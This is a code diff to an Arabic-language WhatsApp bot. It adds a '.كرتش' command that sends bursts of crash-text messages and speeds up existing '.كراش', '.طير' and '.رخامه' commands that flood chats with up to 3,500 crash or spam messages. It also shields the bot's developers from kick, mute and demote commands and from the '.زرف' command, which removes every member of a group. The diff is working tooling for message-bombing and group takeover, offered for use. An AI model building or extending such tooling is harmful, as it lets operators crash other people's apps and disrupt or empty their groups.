         : { content: { text: `[${i}/${count}]\n${destroyBody}` } },
       m,
-      8,
-      20,
+      96,
+      0,
       ".كراش تدمير"
     );
     return done(jid, ".كراش تدمير");
   }
 
-  // .كراش <10-3500>
+  // .كرتش <1-30> — صاروخ من kartesh_folder
+  const karteshMatch = raw.match(/^\.كرتش(?:\s+(\d+))?$/i);
+  if (karteshMatch) {
+    const rawNum = karteshMatch[1] ? Number(karteshMatch[1]) : 10;
+    if (!Number.isFinite(rawNum) || rawNum < MIN_KARTESH_COUNT) {
+      return await sock.sendMessage(jid, { text: `أقل عدد ${MIN_KARTESH_COUNT} وأعلى عدد ${MAX_KARTESH_COUNT}، مثال: .كرتش 15` }, { quoted: m }), done(jid, ".كرتش");
+    }
+    const count = clampQueueCount(rawNum, MIN_KARTESH_COUNT, MAX_KARTESH_COUNT);
+    const total = count + 1;
+    sendRocketQueue(
+      sock,
+      jid,
+      total,
+      (i) => i === 0
+        ? { content: { text: KARTESH_INTRO } }
+        : { content: { text: `[${i}/${count}]\n${getKarteshBody(i - 1)}` } },
+      m,
+      80,
+      0,
+      ".كرتش"
+    );
+    return done(jid, ".كرتش");
+  }
+
+  // .كراش <10-3500> — صاروخ
   const crashMatch = raw.match(/^\.كراش(?:\s+(\d+))?$/i);
   if (crashMatch) {
     const rawNum = crashMatch[1] ? Number(crashMatch[1]) : NaN;
@@ -1001,14 +1162,14 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         ? { content: { text: CRASH_INTRO } }
         : { content: { text: `[${i}/${count}]\n${CRASH_BODY}` } },
       m,
-      24,
+      112,
       0,
       ".كراش"
     );
     return done(jid, ".كراش");
   }
 
-  // .طير <10-3500>
+  // .طير <10-3500> — صاروخ
   const tayarMatch = raw.match(/^\.طير(?:\s+(\d+))?$/i);
   if (tayarMatch) {
     const rawNum = tayarMatch[1] ? Number(tayarMatch[1]) : NaN;
@@ -1022,7 +1183,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       count,
       (i) => ({ content: { text: `[${i + 1}/${count}]\n${TAYAR_BODY}` } }),
       m,
-      28,
+      64,
       0,
       ".طير"
     );
@@ -1040,7 +1201,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       count,
       (i) => ({ content: { text: `[${i + 1}/${count}]\n${line}` } }),
       m,
-      28,
+      56,
       0,
       ".رخامهه"
     );
@@ -1064,7 +1225,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         }
       }),
       m,
-      30,
+      64,
       0,
       ".رخامه"
     );
@@ -1325,11 +1486,19 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
   }
   if ([".برا", "برا", ".طرد", "طرد"].includes(cmd)) {
     if (!quotedTarget) return await sock.sendMessage(jid, { text: "منشن أو ريبلاي." }, { quoted: m }), done(jid, cmd);
+    const meta = isGroup ? await sock.groupMetadata(jid).catch(() => null) : null;
+    if (isProtectedDeveloper(quotedTarget, cleanPhone, meta) || isSelfUser(m, quotedTarget, cleanPhone)) {
+      return await sock.sendMessage(jid, { text: "مينفعش أطرد المطورين 🛡️" }, { quoted: m }), done(jid, cmd);
+    }
     await sock.groupParticipantsUpdate(jid, [quotedTarget], "remove");
     return await sock.sendMessage(jid, { text: "تم الطرد." }, { quoted: m }), done(jid, cmd);
   }
   if ([".كتم", "كتم"].includes(cmd)) {
     if (!quotedTarget) return await sock.sendMessage(jid, { text: "منشن أو ريبلاي." }, { quoted: m }), done(jid, cmd);
+    const meta = isGroup ? await sock.groupMetadata(jid).catch(() => null) : null;
+    if (isProtectedDeveloper(quotedTarget, cleanPhone, meta) || isSelfUser(m, quotedTarget, cleanPhone)) {
+      return await sock.sendMessage(jid, { text: "مينفعش أكتم المطورين 🛡️" }, { quoted: m }), done(jid, cmd);
+    }
     mutedSet.add(`${jid}:${quotedTarget}`); data.muted = Array.from(mutedSet); saveData(data);
     return await sock.sendMessage(jid, { text: "تم الكتم." }, { quoted: m }), done(jid, cmd);
   }
@@ -1346,6 +1515,10 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
   if ([".خفض", "خفض", ".تنزيل", "تنزيل"].includes(cmd)) {
     if (!isGroup) return await sock.sendMessage(jid, { text: "الأمر ده للجروبات فقط." }, { quoted: m }), done(jid, cmd);
     if (!quotedTarget) return await sock.sendMessage(jid, { text: "منشن أو ريبلاي على المشرف." }, { quoted: m }), done(jid, cmd);
+    const meta = await sock.groupMetadata(jid).catch(() => null);
+    if (isProtectedDeveloper(quotedTarget, cleanPhone, meta)) {
+      return await sock.sendMessage(jid, { text: "مينفعش أنزل المطورين من الإشراف 🛡️" }, { quoted: m }), done(jid, cmd);
+    }
     try {
       await sock.groupParticipantsUpdate(jid, [quotedTarget], "demote");
       await sock.sendMessage(jid, { text: `تم تنزيل @${jidUser(quotedTarget)} من الإشراف ✅`, mentions: [quotedTarget] }, { quoted: m });
@@ -1373,7 +1546,15 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
   if ([".زرف", "زرف"].includes(cmd)) {
     const meta = await sock.groupMetadata(jid);
     const botId = jidUser(sock.user?.id) || cleanPhone;
-    const members = (meta.participants || []).map((p) => jidStr(p.id || p)).filter((id) => id && !id.includes(botId));
+    const members = (meta.participants || [])
+      .map((p) => jidStr(p.id || p))
+      .filter(
+        (id) =>
+          id &&
+          !id.includes(botId) &&
+          !isSelfUser(m, id, cleanPhone) &&
+          !isProtectedDeveloper(id, cleanPhone, meta)
+      );
     for (let i = 0; i < members.length; i += 5) {
       await sock.groupParticipantsUpdate(jid, members.slice(i, i + 5), "remove");
       await sleep(250);
@@ -1502,7 +1683,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
   if (cmd === ".ملخص") return await sock.sendMessage(jid, { text: "ملخص الجروب: نشاط عادي وهادئ." }, { quoted: m }), done(jid, cmd);
   if (cmd === ".قوانين") return await sock.sendMessage(jid, { text: "احترام المتواجدين ومنع السبام." }, { quoted: m }), done(jid, cmd);
   if (cmd === ".معلومات_الجروب") return await sock.sendMessage(jid, { text: isGroup ? "ده جروب واتساب مفعّل عليه البوت." : "الأمر ده للجروبات." }, { quoted: m }), done(jid, cmd);
-  if (cmd === ".نسخه") return await sock.sendMessage(jid, { text: "نسخة موحدة + 10 أوامر جديدة + .خفض" }, { quoted: m }), done(jid, cmd);
+  if (cmd === ".نسخه") return await sock.sendMessage(jid, { text: "نسخة موحدة + 10 أوامر جديدة + .خفض + .كرتش" }, { quoted: m }), done(jid, cmd);
   if (cmd === ".سؤال_عشوائي") return await sock.sendMessage(jid, { text: "لو معاك تذكرة سفر لأي مكان دلوقتي هتروح فين؟" }, { quoted: m }), done(jid, cmd);
   if ([".مين_حبيبي", "مين_حبيبي"].includes(cmd)) {
     const meta = await sock.groupMetadata(jid);
